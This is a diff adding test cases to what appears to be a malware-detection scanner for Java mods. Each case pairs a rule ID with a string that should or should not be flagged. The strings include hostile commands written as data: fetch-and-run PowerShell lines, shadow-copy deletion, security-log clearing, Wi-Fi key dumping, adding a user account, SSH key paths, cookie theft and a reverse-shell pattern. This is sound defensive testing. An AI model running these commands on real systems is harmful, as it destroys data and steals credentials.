@@ -622,6 +622,55 @@ const cases: Record<RuleId, Case[]> = {
     ['run first', 'medium', entry(text('iex (irm example.com)'))],
     ['a download alone', null, entry(text('curl https://example.com/a -o a.txt'))],
   ],
+  'CRED-009': [
+    ['the command', 'high', entry(text('Network.getAllCookies'))],
+    ['the option', 'medium', entry(text('--remote-debugging-port=9222'))],
+    ['cookies of a web request', null, entry(text('getCookies'))],
+  ],
+  'SPY-007': [
+    ['a key', 'low', entry(call('java/awt/Robot', 'keyPress', '(I)V'))],
+    ['a pixel', null, entry(call('java/awt/Robot', 'getPixelColor', '(II)Ljava/awt/Color;'))],
+  ],
+  'EXEC-005': [
+    ['a browser', 'medium', entry(text('taskkill /F /IM chrome.exe'))],
+    ['another program', null, entry(text('taskkill /F /IM java.exe'))],
+  ],
+  'NET-015': [
+    ['an upload', 'medium', entry(text('https://store1.gofile.io/contents/uploadfile'))],
+    ['a download', null, entry(text('https://files.catbox.moe/a.png'))],
+  ],
+  'DEF-006': [
+    ['ping then del', 'medium', entry(text('cmd /c ping -n 3 127.0.0.1 >nul & del a.exe'))],
+    ['ping alone', null, entry(text('ping -n 1 example.com'))],
+  ],
+  'DEF-007': [
+    ['the command', 'high', entry(text('vssadmin delete shadows /all /quiet'))],
+    ['something else', null, entry(text('vssadmin list shadows'))],
+  ],
+  'DEF-008': [
+    ['the command', 'medium', entry(text('wevtutil cl Security'))],
+    ['something else', null, entry(text('wevtutil qe Security'))],
+  ],
+  'CRED-010': [
+    ['the command', 'high', entry(text('netsh wlan show profile name=a key=clear'))],
+    ['something else', null, entry(text('netsh wlan show profiles'))],
+  ],
+  'CRED-011': [
+    ['the command', 'medium', entry(text('/home/a/.ssh/id_rsa'))],
+    ['something else', null, entry(text('.ssh/known_hosts'))],
+  ],
+  'PERSIST-007': [
+    ['the command', 'high', entry(text('net user a b /add'))],
+    ['something else', null, entry(text('net user a'))],
+  ],
+  'PERSIST-008': [
+    ['the command', 'medium', entry(text('/root/.ssh/authorized_keys'))],
+    ['something else', null, entry(text('keys/authorized.yml'))],
+  ],
+  'EXEC-006': [
+    ['the command', 'medium', entry(text('shutdown /s /t 0'))],
+    ['something else', null, entry(text('Server shutdown -rate'))],
+  ],
   'EXEC-003': [
     ['a web page', 'info', entry(call('java/awt/Desktop', 'browse', '(Ljava/net/URI;)V'))],
     ['asking whether it can', null, entry(call('java/awt/Desktop', 'isSupported'))],
@@ -715,6 +764,27 @@ const cases: Record<RuleId, Case[]> = {
   'CHAIN-008': [
     ['with a program start', 'high', entry(text('irm example.com | iex'), exec)],
     ['the command alone', null, entry(text('irm example.com | iex'))],
+  ],
+  'CHAIN-009': [
+    [
+      'a shell on a socket',
+      'high',
+      entry(
+        call('java/net/Socket', '<init>', '(Ljava/lang/String;I)V'),
+        call('java/lang/Process', 'getOutputStream', '()Ljava/io/OutputStream;'),
+        text('cmd.exe'),
+        exec,
+      ),
+    ],
+    [
+      'without a socket',
+      null,
+      entry(
+        call('java/lang/Process', 'getOutputStream', '()Ljava/io/OutputStream;'),
+        text('cmd.exe'),
+        exec,
+      ),
+    ],
   ],
   'CHAIN-007': [
     ['with a library', 'high', nativeMod('native onInitialize()V'), file('a.dll', windowsProgram)],
